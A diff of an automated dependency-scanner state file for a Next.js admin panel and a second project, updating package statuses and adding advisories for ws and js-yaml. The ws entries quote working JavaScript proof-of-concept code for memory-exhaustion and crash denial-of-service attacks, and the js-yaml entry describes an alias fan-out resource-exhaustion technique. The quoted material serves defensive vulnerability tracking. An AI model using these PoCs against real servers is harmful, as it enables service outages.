@@ -1,6 +1,6 @@
 {
   "version": "1.1.0",
-  "lastGlobalScanAt": "2026-12-30T18:23:24.270Z",
+  "lastGlobalScanAt": "2026-12-30T22:57:13.491Z",
   "schedulerActive": true,
   "dailyScheduleCron": "30 20 * * *",
   "dailyScheduleLabel": "Her Akşam 20:30 (TSİ / UTC+3)",
@@ -22,10 +22,10 @@
       "verifyCommand": "bun run lint && bun run type-check && bun run test:ci",
       "deployCommand": "vercel --prod --yes",
       "deployTarget": "Vercel",
-      "lastScanAt": "2026-12-30T18:23:09.113Z",
+      "lastScanAt": "2026-12-30T22:54:15.147Z",
       "nextScanAt": "2026-12-31T17:30:00.000Z",
       "lastDeployAt": "2026-12-30T18:23:08.822Z",
-      "status": "HEALTHY",
+      "status": "VULNERABLE",
       "packages": [
         {
           "name": "@hookform/resolvers",
@@ -243,10 +243,9 @@
           "cleanVersion": "16.4.5",
           "section": "dependencies",
           "ecosystem": "npm",
-          "status": "PATCHED",
+          "status": "SAFE",
           "vulnerabilityCount": 0,
-          "recommendedSafeVersion": null,
-          "previousVersion": "16.4.1"
+          "recommendedSafeVersion": null
         },
         {
           "name": "next-themes",
@@ -374,21 +373,19 @@
           "cleanVersion": "8.3.7",
           "section": "dependencies",
           "ecosystem": "npm",
-          "status": "PATCHED",
+          "status": "SAFE",
           "vulnerabilityCount": 0,
-          "recommendedSafeVersion": null,
-          "previousVersion": "8.3.3"
+          "recommendedSafeVersion": null
         },
         {
           "name": "zod",
           "rawSpec": "^4.6.6",
-          "cleanVersion": "4.6.6",
+          "cleanVersion": "4.6.7",
           "section": "dependencies",
           "ecosystem": "npm",
-          "status": "PATCHED",
+          "status": "SAFE",
           "vulnerabilityCount": 0,
-          "recommendedSafeVersion": null,
-          "previousVersion": "4.4.0"
+          "recommendedSafeVersion": null
         },
         {
           "name": "zustand",
@@ -556,10 +553,9 @@
           "cleanVersion": "5.0.5",
           "section": "devDependencies",
           "ecosystem": "npm",
-          "status": "PATCHED",
+          "status": "SAFE",
           "vulnerabilityCount": 0,
-          "recommendedSafeVersion": null,
-          "previousVersion": "5.0.3"
+          "recommendedSafeVersion": null
         },
         {
           "name": "@vitest/ui",
@@ -567,10 +563,9 @@
           "cleanVersion": "5.0.5",
           "section": "devDependencies",
           "ecosystem": "npm",
-          "status": "PATCHED",
+          "status": "SAFE",
           "vulnerabilityCount": 0,
-          "recommendedSafeVersion": null,
-          "previousVersion": "5.0.3"
+          "recommendedSafeVersion": null
         },
         {
           "name": "dotenv",
@@ -585,7 +580,7 @@
         {
           "name": "eslint",
           "rawSpec": "^9.39.4",
-          "cleanVersion": "9.39.4",
+          "cleanVersion": "9.39.5",
           "section": "devDependencies",
           "ecosystem": "npm",
           "status": "SAFE",
@@ -718,10 +713,9 @@
           "cleanVersion": "5.0.5",
           "section": "devDependencies",
           "ecosystem": "npm",
-          "status": "PATCHED",
+          "status": "SAFE",
           "vulnerabilityCount": 0,
-          "recommendedSafeVersion": null,
-          "previousVersion": "5.0.3"
+          "recommendedSafeVersion": null
         },
         {
           "name": "fast-uri",
@@ -729,10 +723,9 @@
           "cleanVersion": "3.1.9",
           "section": "overrides",
           "ecosystem": "npm",
-          "status": "PATCHED",
+          "status": "SAFE",
           "vulnerabilityCount": 0,
-          "recommendedSafeVersion": null,
-          "previousVersion": "3.1.8"
+          "recommendedSafeVersion": null
         },
         {
           "name": "dompurify",
@@ -740,15 +733,14 @@
           "cleanVersion": "3.5.0",
           "section": "overrides",
           "ecosystem": "npm",
-          "status": "PATCHED",
+          "status": "SAFE",
           "vulnerabilityCount": 0,
-          "recommendedSafeVersion": null,
-          "previousVersion": "3.4.18"
+          "recommendedSafeVersion": null
         },
         {
           "name": "postcss",
           "rawSpec": "^8.5.23",
-          "cleanVersion": "8.5.23",
+          "cleanVersion": "8.5.32",
           "section": "overrides",
           "ecosystem": "npm",
           "status": "SAFE",
@@ -771,10 +763,9 @@
           "cleanVersion": "3.4.2",
           "section": "overrides",
           "ecosystem": "npm",
-          "status": "PATCHED",
+          "status": "SAFE",
           "vulnerabilityCount": 0,
-          "recommendedSafeVersion": null,
-          "previousVersion": "3.4.0"
+          "recommendedSafeVersion": null
         },
         {
           "name": "picomatch",
@@ -789,13 +780,12 @@
         {
           "name": "uuid",
           "rawSpec": "^14.0.0",
-          "cleanVersion": "14.0.0",
+          "cleanVersion": "14.0.2",
           "section": "overrides",
           "ecosystem": "npm",
-          "status": "PATCHED",
+          "status": "SAFE",
           "vulnerabilityCount": 0,
-          "recommendedSafeVersion": null,
-          "previousVersion": "14.0.2"
+          "recommendedSafeVersion": null
         },
         {
           "name": "ws",
@@ -803,10 +793,12 @@
           "cleanVersion": "8.23.0",
           "section": "overrides",
           "ecosystem": "npm",
-          "status": "PATCHED",
-          "vulnerabilityCount": 0,
-          "recommendedSafeVersion": null,
-          "previousVersion": "8.21.0"
+          "status": "VULNERABLE",
+          "vulnerabilityCount": 2,
+          "recommendedSafeVersion": "8.23.2",
+          "latestPublishedVersion": "8.23.4",
+          "upgradeRisk": "SAFE_PATCH",
+          "upgradeRiskReason": "Güvenli Patch Güncellemesi (8.23.0 -> 8.23.2)."
         },
         {
           "name": "websocket-driver",
@@ -814,15 +806,14 @@
           "cleanVersion": "0.8.3",
           "section": "overrides",
           "ecosystem": "npm",
-          "status": "PATCHED",
+          "status": "SAFE",
           "vulnerabilityCount": 0,
-          "recommendedSafeVersion": null,
-          "previousVersion": "0.8.2"
+          "recommendedSafeVersion": null
         },
         {
           "name": "esbuild",
           "rawSpec": "^0.28.1",
-          "cleanVersion": "0.28.1",
+          "cleanVersion": "0.28.2",
           "section": "overrides",
           "ecosystem": "npm",
           "status": "SAFE",
@@ -835,25 +826,27 @@
           "cleanVersion": "4.3.2",
           "section": "overrides",
           "ecosystem": "npm",
+          "status": "VULNERABLE",
+          "vulnerabilityCount": 1,
+          "recommendedSafeVersion": "4.3.3",
+          "latestPublishedVersion": "5.6.2",
+          "upgradeRisk": "SAFE_PATCH",
+          "upgradeRiskReason": "Güvenli Patch Güncellemesi (4.3.2 -> 4.3.3)."
+        },
+        {
+          "name": "nanoid",
+          "rawSpec": "^3.3.18",
+          "cleanVersion": "3.3.20",
+          "section": "overrides",
+          "ecosystem": "npm",
           "status": "SAFE",
           "vulnerabilityCount": 0,
           "recommendedSafeVersion": null
         },
         {
-          "name": "nanoid",
-          "rawSpec": "^3.3.18",
-          "cleanVersion": "3.3.18",
-          "section": "overrides",
-          "ecosystem": "npm",
-          "status": "PATCHED",
-          "vulnerabilityCount": 0,
-          "recommendedSafeVersion": null,
-          "previousVersion": "3.3.16"
-        },
-        {
           "name": "prosemirror-view",
           "rawSpec": "^1.42.3",
-          "cleanVersion": "1.42.3",
+          "cleanVersion": "1.42.6",
           "section": "overrides",
           "ecosystem": "npm",
           "status": "SAFE",
@@ -866,15 +859,14 @@
           "cleanVersion": "0.35.5",
           "section": "overrides",
           "ecosystem": "npm",
-          "status": "PATCHED",
+          "status": "SAFE",
           "vulnerabilityCount": 0,
-          "recommendedSafeVersion": null,
-          "previousVersion": "0.35.4"
+          "recommendedSafeVersion": null
         },
         {
           "name": "@babel/core",
           "rawSpec": "^7.29.6",
-          "cleanVersion": "7.29.6",
+          "cleanVersion": "7.29.7",
           "section": "overrides",
           "ecosystem": "npm",
           "status": "SAFE",
@@ -894,7 +886,7 @@
         {
           "name": "baseline-browser-mapping",
           "rawSpec": "^2.11.25",
-          "cleanVersion": "2.11.25",
+          "cleanVersion": "2.11.27",
           "section": "overrides",
           "ecosystem": "npm",
           "status": "SAFE",
@@ -904,7 +896,7 @@
         {
           "name": "browserslist",
           "rawSpec": "^4.29.0",
-          "cleanVersion": "4.29.0",
+          "cleanVersion": "4.29.3",
           "section": "overrides",
           "ecosystem": "npm",
           "status": "SAFE",
@@ -914,46 +906,42 @@
         {
           "name": "cross-spawn",
           "rawSpec": "^7.1.1",
-          "cleanVersion": "7.1.1",
+          "cleanVersion": "7.1.2",
           "section": "overrides",
           "ecosystem": "npm",
-          "status": "PATCHED",
+          "status": "SAFE",
           "vulnerabilityCount": 0,
-          "recommendedSafeVersion": null,
-          "previousVersion": "7.0.6"
+          "recommendedSafeVersion": null
         },
         {
           "name": "seroval",
           "rawSpec": "^1.6.11",
-          "cleanVersion": "1.6.11",
+          "cleanVersion": "1.9.4",
           "section": "overrides",
           "ecosystem": "npm",
-          "status": "PATCHED",
+          "status": "SAFE",
           "vulnerabilityCount": 0,
-          "recommendedSafeVersion": null,
-          "previousVersion": "1.6.10"
+          "recommendedSafeVersion": null
         },
         {
           "name": "source-map-js",
           "rawSpec": "^1.2.2",
-          "cleanVersion": "1.2.2",
+          "cleanVersion": "1.3.0",
           "section": "overrides",
           "ecosystem": "npm",
-          "status": "PATCHED",
+          "status": "SAFE",
           "vulnerabilityCount": 0,
-          "recommendedSafeVersion": null,
-          "previousVersion": "1.2.1"
+          "recommendedSafeVersion": null
         },
         {
           "name": "undici",
           "rawSpec": "^8.12.2",
-          "cleanVersion": "8.12.2",
+          "cleanVersion": "8.14.1",
           "section": "overrides",
           "ecosystem": "npm",
-          "status": "PATCHED",
+          "status": "SAFE",
           "vulnerabilityCount": 0,
-          "recommendedSafeVersion": null,
-          "previousVersion": "8.11.2"
+          "recommendedSafeVersion": null
         },
         {
           "name": "minimatch",
@@ -961,21 +949,19 @@
           "cleanVersion": "11.0.25",
           "section": "overrides",
           "ecosystem": "npm",
-          "status": "PATCHED",
+          "status": "SAFE",
           "vulnerabilityCount": 0,
-          "recommendedSafeVersion": null,
-          "previousVersion": "11.0.10"
+          "recommendedSafeVersion": null
         },
         {
           "name": "zod",
           "rawSpec": "^4.6.6",
-          "cleanVersion": "4.6.6",
+          "cleanVersion": "4.6.7",
           "section": "overrides",
           "ecosystem": "npm",
-          "status": "PATCHED",
+          "status": "SAFE",
           "vulnerabilityCount": 0,
-          "recommendedSafeVersion": null,
-          "previousVersion": "4.4.0"
+          "recommendedSafeVersion": null
         },
         {
           "name": "semver",
@@ -983,10 +969,9 @@
           "cleanVersion": "7.8.6",
           "section": "overrides",
           "ecosystem": "npm",
-          "status": "PATCHED",
+          "status": "SAFE",
           "vulnerabilityCount": 0,
-          "recommendedSafeVersion": null,
-          "previousVersion": "7.8.5"
+          "recommendedSafeVersion": null
         },
         {
           "name": "parse5",
@@ -994,13 +979,97 @@
           "cleanVersion": "8.1.1",
           "section": "overrides",
           "ecosystem": "npm",
-          "status": "PATCHED",
+          "status": "SAFE",
           "vulnerabilityCount": 0,
-          "recommendedSafeVersion": null,
-          "previousVersion": "8.0.1"
+          "recommendedSafeVersion": null
         }
       ],
-      "vulnerabilities": [],
+      "vulnerabilities": [
+        {
+          "id": "GHSA-rx28-c24h-x234",
+          "cveId": "CVE-2026-162253",
+          "aliases": [
+            "CVE-2026-162253"
+          ],
+          "packageName": "ws",
+          "ecosystem": "npm",
+          "installedVersion": "8.23.0",
+          "fixedVersion": "8.23.2",
+          "severity": "HIGH",
+          "cvssScore": 8.1,
+          "summary": "ws: Memory exhaustion DoS via retained backing buffers",
+          "details": "### Impact\n\nA peer can send an incomplete message in fragments and force the other peer to retain a larger backing buffer for each fragment, of which only a few bytes count toward `maxPayload`, keeping those buffers alive until the message completes or memory is exhausted.\n\n### Proof of concept\n\n```js\nimport http from 'node:http';\nimport { WebSocketServer } from 'ws';\n\nconst maxFragments = 16 * 1024;\n\nconst wss = new WebSocketServer({\n  maxPayload: maxFragments,\n  maxFragments,\n  port: 0\n});\n\nwss.on('connection', function (ws) {\n  ws.on('error', console.error);\n\n  let pongCount = 0;\n\n  ws.on('pong', function () {\n    if (++pongCount === 500 * maxFragments) {\n      setInterval(function () {\n        console.log(\n          'ArrayBuffer memory usage (MiB): %d',\n          Math.round(process.memoryUsage().arrayBuffers / 1048576)\n        );\n      }, 1000);\n    }\n  });\n});\n\nwss.on('listening', function () {\n  const request = http.request({\n    port: wss.address().port,\n    headers: {\n      Connection: 'Upgrade',\n      Upgrade: 'websocket',\n      'Sec-WebSocket-Key': 'dGhlIHNhbXBsZSBub25jZQ==',\n      'Sec-WebSocket-Version': 13\n    }\n  });\n\n  request.on('upgrade', function (response, socket) {\n    const pong = Buffer.concat([\n      Buffer.from('8afd00000000', 'hex'),\n      Buffer.alloc(125)\n    ]);\n    const pongs = new Array(500).fill(pong);\n\n    // Chunks made of a 1-byte non-final fragment followed by 500 pongs, so\n    // that the fragment is a view into a buffer of about 64 KiB.\n    const firstChunk = Buffer.concat([\n      Buffer.from('02810000000061', 'hex'),\n      ...pongs\n    ]);\n    const nextChunk = Buffer.concat([\n      Buffer.from('00810000000061', 'hex'),\n      ...pongs\n    ]);\n\n    let i = 0;\n\n    function write() {\n      while (i < maxFragments) {\n        const chunk = i++ === 0 ? firstChunk : nextChunk;\n        if (!socket.write(chunk)) break;\n      }\n    }\n\n    socket.on('drain', write);\n    write();\n  });\n\n  request.end();\n});\n```\n\n### Patches\n\nThe vulnerabi",
+          "publishedAt": "2026-12-30T21:10:48Z",
+          "references": [
+            "https://github.com/websockets/ws/security/advisories/GHSA-rx28-c24h-x234",
+            "https://nvd.nist.gov/vuln/detail/CVE-2026-162253",
+            "https://github.com/websockets/ws/commit/2ae4ecea981b9e9be2c9e09aee87876878b08663",
+            "https://github.com/websockets/ws/commit/31df89f3af335bf9aab5e93e01d953fd34a34992",
+            "https://github.com/websockets/ws/commit/323423bb1101a2eeb50c16aec46ce1487f4d590a",
+            "https://github.com/websockets/ws/commit/57a187f6d09e28849df57193ae3b607fea1958a8"
+          ],
+          "isDirect": false,
+          "dependencySection": "overrides",
+          "upgradeRisk": "SAFE_PATCH",
+          "upgradeRiskReason": "Güvenli Patch Güncellemesi (8.23.0 -> 8.23.2)."
+        },
+        {
+          "id": "GHSA-w7p6-25gg-jppr",
+          "cveId": "CVE-2026-162252",
+          "aliases": [
+            "CVE-2026-162252"
+          ],
+          "packageName": "ws",
+          "ecosystem": "npm",
+          "installedVersion": "8.23.0",
+          "fixedVersion": "8.23.2",
+          "severity": "HIGH",
+          "cvssScore": 8.1,
+          "summary": "ws: DoS via uncaught TypeError when parsing WebSocket frames",
+          "details": "### Impact\n\nA peer can crash the other peer's process by sending properly timed frames that trigger a bug resulting in an uncaught `TypeError`.\n\n### Proof of concept\n\n```js\nimport http from 'node:http';\nimport zlib from 'node:zlib';\nimport { Sender, WebSocketServer } from 'ws';\n\nconst wss = new WebSocketServer({\n  perMessageDeflate: true,\n  port: 0\n});\n\nwss.on('connection', function (ws) {\n  ws.on('error', console.error);\n});\n\nwss.on('listening', function () {\n  const request = http.request({\n    port: wss.address().port,\n    headers: {\n      Connection: 'Upgrade',\n      Upgrade: 'websocket',\n      'Sec-WebSocket-Extensions': 'permessage-deflate',\n      'Sec-WebSocket-Key': 'dGhlIHNhbXBsZSBub25jZQ==',\n      'Sec-WebSocket-Version': 13\n    }\n  });\n\n  request.on('error', console.error);\n\n  request.on('upgrade', function (response, socket) {\n    const data = Buffer.alloc(15 * 1024 * 1024, 'a');\n    let payload = zlib.deflateRawSync(data, {\n      finishFlush: zlib.constants.Z_SYNC_FLUSH\n    });\n\n    payload = payload.subarray(0, -4);\n\n    const options = {\n      fin: true,\n      rsv1: false,\n      opcode: 0x01,\n      mask: true,\n      readOnly: true\n    };\n\n    // A text frame with a compressed payload.\n    const frame1 = Buffer.concat(\n      Sender.frame(payload, { ...options, rsv1: true })\n    );\n\n    // A text frame with invalid UTF-8.\n    const frame2 = Buffer.concat(Sender.frame(Buffer.from([0xf8]), options));\n\n    socket.write(frame1);\n\n    setTimeout(function () {\n      socket.write(frame2);\n    }, 15);\n\n    setTimeout(function () {\n      socket.write('a');\n    }, 30);\n  });\n\n  request.end();\n});\n```\n\n### Workarounds\n\nIn vulnerable versions outside the 8.17.0 to 8.23.2 range, the issue can be prevented by disabling the `permessage-deflate` extension, which is already disabled by default on the server.\n\n### Patches\n\nThe vulnerability was fixed in ws@8.23.2 (https://github.com/websockets/ws/commit/3f52e49b796ea15af56bccfd0016e4c694477c19) and backported to ws@7.5.1",
+          "publishedAt": "2026-12-30T21:17:40Z",
+          "references": [
+            "https://github.com/websockets/ws/security/advisories/GHSA-w7p6-25gg-jppr",
+            "https://nvd.nist.gov/vuln/detail/CVE-2026-162252",
+            "https://github.com/websockets/ws/commit/3f52e49b796ea15af56bccfd0016e4c694477c19",
+            "https://github.com/websockets/ws/commit/68827a9ff3419af6e4da7f6cdabd0f3adabfb462",
+            "https://github.com/websockets/ws/commit/8921bb52117ba14421562fb44834028cd2bc2d5c",
+            "https://github.com/websockets/ws/commit/a0085f72019cc0645edb55d787a57b170626ead4"
+          ],
+          "isDirect": false,
+          "dependencySection": "overrides",
+          "upgradeRisk": "SAFE_PATCH",
+          "upgradeRiskReason": "Güvenli Patch Güncellemesi (8.23.0 -> 8.23.2)."
+        },
+        {
+          "id": "GHSA-2xrw-5p2q-h55j",
+          "cveId": "CVE-2026-162278",
+          "aliases": [
+            "CVE-2026-162278"
+          ],
+          "packageName": "js-yaml",
+          "ecosystem": "npm",
+          "installedVersion": "4.3.2",
+          "fixedVersion": "4.3.3",
+          "severity": "HIGH",
+          "cvssScore": 8.1,
+          "summary": "js-yaml: Uncontrolled Resource Consumption",
+          "details": "### Summary\n\nUnbounded CPU and memory amplification (quadratic in input size, leading to an uncatchable process crash) when loading a YAML document that uses alias fan-out inside complex (sequence) mapping keys. The key-normalization step stringifies such keys by joining the sequence, and the existing guard only rejects *nested* arrays, not repeated alias references inside a flat array.\n\n- **Affected (default configuration):** js-yaml 3.x (latest 3.14.0, via\n  `safeLoad`) and 4.x (latest 4.3.2, via `load`)\n\nMeasured with the one-command PoC package (3 consecutive green runs): js-yaml 4.3.2 load() retains a 3.4 GB heap from a 972 KB document (>3,500x amplification); 3.14.0 safeLoad() 1.38 GB from 480 KB. A 1.2 MB input against a 512 MB heap cap kills the process with V8 'FATAL ERROR: JavaScript heap out of memory' (exit 134) - uncatchable by try/catch, so a service cannot convert it into a handled 4xx.\n\n### Details\n\nWhen a mapping key is a sequence (`? [ ... ]`), js-yaml converts it to a string for the `{}`-object mapping representation:\n\n- v3: `lib/js-yaml/loader.js`, `storeMappingPair()` (L318) → `String(keyNode)`\n- v4: `lib/loader.js`, `storeMappingPair()` (L404) → `String(keyNode)`\n\nBoth versions contain a guard against arrays nested inside keys, introduced because nested arrays \"explode exponentially when stringified via aliases\". However, a **flat** array key may repeat the *same alias* any number of times. Joining `[*s, *s, ...]` where `&s` is a string of length `L` costs `F * L` characters of work and produces a `F * L`-character property key, while the input only spends `L + 6*F` bytes. Balancing `L ≈ 6F` makes total cost quadratic in input size, and the joined strings are retained as property names of the result object, so heap consumption scales with the work.\n\nThe duplicate-key check does not mitigate this: making each joined key unique (a short distinct prefix per key) bypasses it, and every added key allocates another joined string.\n\nA single oversized ",
+          "publishedAt": "2026-12-30T21:02:36Z",
+          "references": [
+            "https://github.com/nodeca/js-yaml/security/advisories/GHSA-2xrw-5p2q-h55j",
+            "https://nvd.nist.gov/vuln/detail/CVE-2026-162278",
+            "https://github.com/nodeca/js-yaml/commit/2fbe17867418b25539505696c8f00894dc1e243f",
+            "https://github.com/nodeca/js-yaml/commit/6fadd42338281b99b4d2d1cffe38e46b6adb3955",
+            "https://gist.github.com/Haruka-Kaya/7e547eb4d5528ea1d8b596105f8b69dd",
+            "https://github.com/nodeca/js-yaml"
+          ],
+          "isDirect": false,
+          "dependencySection": "overrides",
+          "upgradeRisk": "SAFE_PATCH",
+          "upgradeRiskReason": "Güvenli Patch Güncellemesi (4.3.2 -> 4.3.3)."
+        }
+      ],
       "manifestRaw": "{\n  \"name\": \"elly-admin-panel\",\n  \"version\": \"0.1.0\",\n  \"private\": true,\n  \"scripts\": {\n    \"dev\": \"NODE_OPTIONS='--inspect' next dev --port 3333\",\n    \"dev:turbo\": \"NODE_OPTIONS='--inspect' next dev --port 3333\",\n    \"build\": \"next build\",\n    \"start\": \"next start\",\n    \"lint\": \"eslint src\",\n    \"lint:fix\": \"eslint src --fix\",\n    \"type-check\": \"tsc --noEmit\",\n    \"format\": \"prettier --write .\",\n    \"format:check\": \"prettier --check .\",\n    \"test\": \"vitest\",\n    \"test:ui\": \"vitest --ui\",\n    \"test:run\": \"vitest run\",\n    \"test:watch\": \"vitest watch\",\n    \"test:coverage\": \"vitest run --coverage\",\n    \"test:ci\": \"vitest run --coverage --reporter=verbose\",\n    \"prepare\": \"husky\",\n    \"analyze\": \"ANALYZE=true next build\",\n    \"perf:audit\": \"node scripts/performance-audit.mjs\",\n    \"perf:build\": \"ANALYZE=true next build && node scripts/performance-audit.mjs\",\n    \"load-test\": \"k6 run scripts/load-test.k6.js\",\n    \"load-test:local\": \"BASE_URL=http://localhost:3000 k6 run scripts/load-test.k6.js\",\n    \"load-test:quick\": \"k6 run --vus 10 --duration 30s scripts/load-test.k6.js\",\n    \"sonar\": \"bunx sonar-scanner\",\n    \"sbom:generate\": \"bunx @cyclonedx/cdxgen -o bom.json --format json\",\n    \"sbom:upload\": \"bash scripts/upload-sbom.sh\"\n  },\n  \"lint-staged\": {\n    \"*.{js,jsx,ts,tsx,json,css,scss,md}\": [\n      \"prettier --write\"\n    ]\n  },\n  \"dependencies\": {\n    \"@hookform/resolvers\": \"^5.9.1\",\n    \"@monaco-editor/react\": \"^4.7.0\",\n    \"@radix-ui/react-dropdown-menu\": \"^2.1.24\",\n    \"@radix-ui/react-label\": \"^2.1.15\",\n    \"@radix-ui/react-slot\": \"^1.3.3\",\n    \"@stomp/stompjs\": \"^7.3.0\",\n    \"@tanstack/react-query\": \"^5.104.1\",\n    \"@tanstack/react-query-devtools\": \"^5.104.1\",\n    \"@tiptap/extension-image\": \"^3.31.4\",\n    \"@tiptap/pm\": \"^3.34.0\",\n    \"@tiptap/react\": \"^3.31.4\",\n    \"@tiptap/starter-kit\": \"^3.31.4\",\n    \"@types/jsonwebtoken\": \"^9.0.10\",\n    \"@types/swagger-jsdoc\": \"^6.0.4\",\n    \"@types/swagger-ui-react\": \"^5.18.0\",\n    \"ajv\": \"^8.20.0\",\n    \"class-variance-authority\": \"^0.7.1\",\n    \"clsx\": \"^2.1.1\",\n    \"framer-motion\": \"^14.0.0\",\n    \"jsonwebtoken\": \"^9.0.3\",\n    \"lucide-react\": \"^1.52.0\",\n    \"next\": \"16.4.5\",\n    \"next-themes\": \"^0.4.6\",\n    \"qrcode.react\": \"^4.2.0\",\n    \"react\": \"^19.3.0\",\n    \"react-dom\": \"^19.3.0\",\n    \"react-hook-form\": \"^7.89.0\",\n    \"react-icons\": \"^5.7.0\",\n    \"sockjs-client\": \"^1.6.1\",\n    \"sonner\": \"^2.0.8\",\n    \"tailwind-merge\": \"^3.7.0\",\n    \"tailwindcss-animate\": \"^1.0.7\",\n    \"tw-animate-css\": \"^1.4.0\",\n    \"uuid\": \"^14.0.2\",\n    \"vite\": \"^8.3.7\",\n    \"zod\": \"^4.6.6\",\n    \"zustand\": \"^5.0.15\"\n  },\n  \"devDependencies\": {\n    \"@eslint/eslintrc\": \"^3.3.7\",\n    \"@eslint/js\": \"^10.0.1\",\n    \"@next/bundle-analyzer\": \"^16.3.8\",\n    \"@next/eslint-plugin-next\": \"^16.3.8\",\n    \"@tailwindcss/postcss\": \"^4.3.3\",\n    \"@tanstack/eslint-plugin-query\": \"^5.104.1\",\n    \"@testing-library/jest-dom\": \"^7.0.1\",\n    \"@testing-library/react\": \"^16.3.3\",\n    \"@testing-library/user-event\": \"^14.6.7\",\n    \"@types/node\": \"^26.6.4\",\n    \"@types/react\": \"^19.3.0\",\n    \"@types/react-dom\": \"^19.3.0\",\n    \"@types/sockjs-client\": \"^1.5.4\",\n    \"@types/uuid\": \"^11.0.0\",\n    \"@vitejs/plugin-react\": \"^6.1.1\",\n    \"@vitest/coverage-v8\": \"^5.0.5\",\n    \"@vitest/ui\": \"^5.0.5\",\n    \"dotenv\": \"^18.0.5\",\n    \"eslint\": \"^9.39.4\",\n    \"eslint-config-next\": \"16.3.8\",\n    \"eslint-plugin-react\": \"^7.37.5\",\n    \"eslint-plugin-react-hooks\": \"^7.1.1\",\n    \"husky\": \"^9.1.7\",\n    \"jsdom\": \"^30.1.2\",\n    \"lint-staged\": \"^17.6.0\",\n    \"prettier\": \"^3.9.9\",\n    \"prettier-plugin-tailwindcss\": \"^0.8.1\",\n    \"tailwindcss\": \"^4.3.3\",\n    \"tsx\": \"^4.23.15\",\n    \"typescript\": \"~6.0.3\",\n    \"typescript-eslint\": \"^8.71.0\",\n    \"vitest\": \"^5.0.5\"\n  },\n  \"overrides\": {\n    \"fast-uri\": \"^3.1.9\",\n    \"dompurify\": \"^3.5.0\",\n    \"postcss\": \"^8.5.23\",\n    \"yaml\": \"^2.8.3\",\n    \"flatted\": \"^3.4.2\",\n    \"picomatch\": \"^2.3.2\",\n    \"uuid\": \"^14.0.0\",\n    \"ws\": \"^8.23.0\",\n    \"websocket-driver\": \"^0.8.3\",\n    \"esbuild\": \"^0.28.1\",\n    \"js-yaml\": \"^4.3.2\",\n    \"nanoid\": \"^3.3.18\",\n    \"prosemirror-view\": \"^1.42.3\",\n    \"sharp\": \"^0.35.5\",\n    \"@babel/core\": \"^7.29.6\",\n    \"@humanfs/node\": \"^0.17.0\",\n    \"baseline-browser-mapping\": \"^2.11.25\",\n    \"browserslist\": \"^4.29.0\",\n    \"cross-spawn\": \"^7.1.1\",\n    \"seroval\": \"^1.6.11\",\n    \"source-map-js\": \"^1.2.2\",\n    \"undici\": \"^8.12.2\",\n    \"minimatch\": \"^11.0.25\",\n    \"zod\": \"^4.6.6\",\n    \"semver\": \"^7.8.6\",\n    \"parse5\": \"^8.1.1\"\n  }\n}\n"
     },
     {
@@ -1019,9 +1088,9 @@
       "verifyCommand": "bun run lint && bun run type-check && bun run format:check",
       "deployCommand": "vercel --prod --yes",
       "deployTarget": "Vercel",
-      "lastScanAt": "2026-12-30T18:23:16.441Z",
+      "lastScanAt": "2026-12-30T22:57:13.343Z",
       "nextScanAt": "2026-12-31T17:30:00.000Z",
-      "lastDeployAt": "2026-12-30T18:23:16.076Z",
+      "lastDeployAt": "2026-12-30T22:57:13.343Z",
       "status": "HEALTHY",
       "packages": [
         {
@@ -1247,7 +1316,7 @@
         {
           "name": "js-yaml",
           "rawSpec": "^5.4.2",
-          "cleanVersion": "5.4.2",
+          "cleanVersion": "5.6.0",
           "section": "dependencies",
           "ecosystem": "npm",
           "status": "SAFE",
@@ -1407,13 +1476,12 @@
         {
           "name": "vite",
           "rawSpec": "^8.3.7",
-          "cleanVersion": "8.3.7",
+          "cleanVersion": "8.4.4",
           "section": "dependencies",
           "ecosystem": "npm",
-          "status": "PATCHED",
+          "status": "SAFE",
           "vulnerabilityCount": 0,
-          "recommendedSafeVersion": null,
-          "previousVersion": "8.3.3"
+          "recommendedSafeVersion": null
         },
         {
           "name": "zod",
@@ -1451,10 +1519,9 @@
           "cleanVersion": "0.17.0",
           "section": "devDependencies",
           "ecosystem": "npm",
-          "status": "PATCHED",
+          "status": "SAFE",
           "vulnerabilityCount": 0,
-          "recommendedSafeVersion": null,
-          "previousVersion": "0.15.1"
+          "recommendedSafeVersion": null
         },
         {
           "name": "@next/bundle-analyzer",
@@ -1592,10 +1659,9 @@
           "cleanVersion": "5.0.5",
           "section": "devDependencies",
           "ecosystem": "npm",
-          "status": "PATCHED",
+          "status": "SAFE",
           "vulnerabilityCount": 0,
-          "recommendedSafeVersion": null,
-          "previousVersion": "5.0.3"
+          "recommendedSafeVersion": null
         },
         {
           "name": "@vitest/ui",
@@ -1603,10 +1669,9 @@
           "cleanVersion": "5.0.5",
           "section": "devDependencies",
           "ecosystem": "npm",
-          "status": "PATCHED",
+          "status": "SAFE",
           "vulnerabilityCount": 0,
-          "recommendedSafeVersion": null,
-          "previousVersion": "5.0.3"
+          "recommendedSafeVersion": null
         },
         {
           "name": "beasties",
@@ -1641,7 +1706,7 @@
         {
           "name": "eslint",
           "rawSpec": "^9.39.4",
-          "cleanVersion": "9.39.4",
+          "cleanVersion": "9.39.5",
           "section": "devDependencies",
           "ecosystem": "npm",
           "status": "SAFE",
@@ -1704,10 +1769,9 @@
           "cleanVersion": "13.8.0",
           "section": "devDependencies",
           "ecosystem": "npm",
-          "status": "PATCHED",
+          "status": "SAFE",
           "vulnerabilityCount": 0,
-          "recommendedSafeVersion": null,
-          "previousVersion": "13.5.0"
+          "recommendedSafeVersion": null
         },
         {
           "name": "lint-staged",
@@ -1815,10 +1879,9 @@
           "cleanVersion": "5.0.5",
           "section": "devDependencies",
           "ecosystem": "npm",
-          "status": "PATCHED",
+          "status": "SAFE",
           "vulnerabilityCount": 0,
-          "recommendedSafeVersion": null,
-          "previousVersion": "5.0.3"
+          "recommendedSafeVersion": null
         },
         {
           "name": "web-vitals",
@@ -1836,26 +1899,24 @@
           "cleanVersion": "3.1.9",
           "section": "overrides",
           "ecosystem": "npm",
-          "status": "PATCHED",
+          "status": "SAFE",
           "vulnerabilityCount": 0,
-          "recommendedSafeVersion": null,
-          "previousVersion": "3.1.8"
+          "recommendedSafeVersion": null
         },
         {
           "name": "ip-address",
           "rawSpec": "^10.7.4",
-          "cleanVersion": "10.7.4",
+          "cleanVersion": "10.7.5",
           "section": "overrides",
           "ecosystem": "npm",
-          "status": "PATCHED",
+          "status": "SAFE",
           "vulnerabilityCount": 0,
-          "recommendedSafeVersion": null,
-          "previousVersion": "10.5.0"
+          "recommendedSafeVersion": null
         },
         {
           "name": "postcss",
           "rawSpec": "^8.5.26",
-          "cleanVersion": "8.5.26",
+          "cleanVersion": "8.5.28",
           "section": "overrides",
           "ecosystem": "npm",
           "status": "SAFE",
